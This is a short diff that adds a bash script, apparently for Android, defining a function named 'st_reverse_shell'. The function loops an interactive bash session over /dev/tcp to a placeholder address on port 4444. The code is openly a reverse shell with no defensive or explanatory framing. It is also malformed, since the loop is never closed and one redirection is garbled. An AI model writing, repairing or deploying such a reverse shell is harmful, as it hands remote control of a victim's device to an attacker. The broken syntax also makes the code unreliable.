@@ -1,0 +1,11 @@
+#!/system/bin/bash
+
+st_reverse_shell(){
+
+  local ip="0.0.0.0"
+  local porta=4444
+
+  while true; do
+   bash -i > /dev/tcp/$ip/$porta > 2&1 
+
+}
